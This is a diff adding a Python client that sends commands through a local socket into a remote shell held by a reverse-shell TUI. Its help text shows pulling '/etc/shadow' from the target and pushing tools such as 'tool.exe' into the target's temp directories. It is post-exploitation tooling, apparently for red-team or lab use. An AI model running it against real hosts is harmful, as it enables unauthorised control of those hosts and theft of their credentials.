@@ -1,0 +1,209 @@
+#!/usr/bin/env python3
+"""Send a command into the shell connected to a revshell TUI, print its output.
+
+Each TUI instance (./shell [NAME]) serves its own unix socket while it runs:
+  ./shell        -> .cli.sock
+  ./shell srv01  -> .cli-srv01.sock
+
+This script injects the command into the connected remote shell and prints the
+output the TUI captures back (per-command random markers, so a command that
+timed out can never leak its output into the next one).
+
+  ./cli 'id'                  one-shot (default socket; if absent, the only
+                              named one — error if ambiguous)
+  ./cli -s srv01 'id'         target the instance named srv01
+  ./cli -t 120 './slow.sh'    override the 30s output-capture timeout
+  ./cli -l                    list running instances with their status line
+  ./cli -s srv01 --status     sessions, ports, pty/stability, transfer state
+  ./cli -s srv01 --sigint     send SIGINT (cancels on pty shells)
+  ./cli -s srv01 --stabilize  launch the detached pty shell now
+  ./cli -s srv01 --cancel     abort the running file transfer
+  ./cli -a 'find / -name x'   detached job: prints `ok job=N` immediately,
+                              poll with ./cli --job N (slow recon, package ops)
+  ./cli --job N               fetch a job's status/output
+  ./cli -d /etc/shadow        download: target pushes the file to the TUI's
+                              HTTP file server (saved in downloads/)
+  ./cli -u ./tool.exe         upload: target pulls the file from the TUI's
+                              HTTP file server (to /tmp or C:\\Windows\\Temp)
+  ./cli                       interactive: one command per line, Ctrl+D quits
+"""
+import glob
+import os
+import socket
+import sys
+
+DIR = os.path.dirname(os.path.abspath(__file__))
+DEFAULT = os.path.join(DIR, ".cli.sock")
+
+
+def list_sockets():
+    found = sorted(glob.glob(os.path.join(DIR, ".cli-*.sock")))
+    if os.path.exists(DEFAULT):
+        found.insert(0, DEFAULT)
+    return found
+
+
+def pick_socket(name):
+    path = os.path.join(DIR, f".cli-{name}.sock") if name else DEFAULT
+    if not name and not os.path.exists(path):
+        found = sorted(glob.glob(os.path.join(DIR, ".cli-*.sock")))
+        if len(found) == 1:
+            print(f"(no default .cli.sock — using {os.path.basename(found[0])})",
+                  file=sys.stderr)
+            return found[0]
+        if len(found) > 1:
+            names = ", ".join(os.path.basename(p)[5:-5] for p in found)
+            sys.exit(f"multiple instances running ({names}) — use -s <name>")
+    return path
+
+
+def run(bridge, cmd, timeout):
+    s = socket.socket(socket.AF_UNIX, socket.SOCK_STREAM)
+    s.settimeout(timeout + 10)
+    try:
+        s.connect(bridge)
+    except OSError:
+        sys.exit(f"revshell TUI not running ({os.path.basename(bridge)}) "
+                 f"— start ./shell first")
+    timed_out = False
+    out = b""
+    try:
+        if timeout != 30:
+            s.sendall(f"@timeout {timeout}\n".encode())
+        s.sendall(cmd.encode() + b"\n")
+        try:
+            while True:
+                chunk = s.recv(65536)
+                if not chunk:
+                    break
+                out += chunk
+        except socket.timeout:
+            timed_out = True
+    finally:
+        s.close()
+    text = out.decode(errors="replace")
+    if text.startswith("ERR "):
+        sys.exit(text.strip())
+    if not text:
+        if timed_out:
+            sys.exit(f"no reply within {timeout}s — the command may still be "
+                     f"running; retry with a larger -t (or check --status)")
+        return 0
+    sys.stdout.write(text)
+    if not text.endswith("\n"):
+        sys.stdout.write("\n")
+    return 0
+
+
+def status_line(path):
+    """One @status round trip; the kv summary line, or why it failed."""
+    try:
+        s = socket.socket(socket.AF_UNIX, socket.SOCK_STREAM)
+        s.settimeout(2)
+        s.connect(path)
+        s.sendall(b"@status\n")
+        out = b""
+        while True:
+            chunk = s.recv(65536)
+            if not chunk:
+                break
+            out += chunk
+    except OSError:
+        return "not answering"
+    finally:
+        try:
+            s.close()
+        except OSError:
+            pass
+    lines = out.decode(errors="replace").strip().splitlines()
+    return lines[0] if lines else "empty reply"
+
+
+def main():
+    args = sys.argv[1:]
+    timeout = None
+    name = None
+    xfer = None
+    direct = None
+    async_run = False
+    job_id = None
+    while args and args[0] in ("-t", "-s", "-d", "-u", "-l", "--list",
+                               "--status", "--sigint", "--stabilize",
+                               "--cancel", "-a", "--async", "--job"):
+        flag = args.pop(0)
+        if flag in ("-l", "--list"):
+            socks = list_sockets()
+            if not socks:
+                print("no TUI instances running")
+                return 0
+            for path in socks:
+                tag = " (default)" if path == DEFAULT else ""
+                print(f"{os.path.basename(path)}{tag}: {status_line(path)}")
+            return 0
+        if flag in ("--status", "--sigint", "--stabilize", "--cancel"):
+            direct = {"--status": "@status", "--sigint": "@sigint",
+                      "--stabilize": "@stabilize",
+                      "--cancel": "@cancel"}[flag]
+            continue
+        if flag in ("-a", "--async"):
+            async_run = True
+            continue
+        try:
+            val = args.pop(0)
+        except IndexError:
+            sys.exit(f"{flag} needs an argument")
+        if flag == "-t":
+            try:
+                timeout = int(val)
+            except ValueError:
+                sys.exit("-t needs an integer number of seconds")
+        elif flag == "-s":
+            name = val
+        elif flag == "--job":
+            job_id = val
+        elif flag == "-d":
+            xfer = f"@dl {val}"
+        else:
+            xfer = f"@ul {val}"
+    bridge = pick_socket(name)
+    if direct:
+        if xfer or async_run or job_id or args:
+            sys.exit("no command/transfer expected with --status/--sigint/"
+                     "--stabilize/--cancel")
+        sys.exit(run(bridge, direct, timeout or 30))
+    if job_id:
+        if xfer or async_run or args:
+            sys.exit("no command expected with --job")
+        sys.exit(run(bridge, f"@job {job_id}", timeout or 60))
+    if async_run:
+        if xfer or job_id or not args:
+            sys.exit("-a needs a command and nothing else")
+        sys.exit(run(bridge, "@run_async " + " ".join(args), timeout or 30))
+    if xfer:
+        if args:
+            sys.exit("no command expected with -d/-u")
+        sys.exit(run(bridge, xfer, timeout or 120))
+    timeout = timeout or 30
+    if not args:
+        args = None
+    if args:
+        sys.exit(run(bridge, " ".join(args), timeout))
+    print("interactive — one command per line, Ctrl+D to quit", file=sys.stderr)
+    while True:
+        try:
+            line = input("cli> ")
+        except (EOFError, KeyboardInterrupt):
+            print()
+            break
+        line = line.strip()
+        if not line:
+            continue
+        try:
+            run(bridge, line, timeout)
+        except SystemExit as exc:
+            print(exc.code if exc.code else exc, file=sys.stderr)
+    return 0
+
+
+if __name__ == "__main__":
+    main()
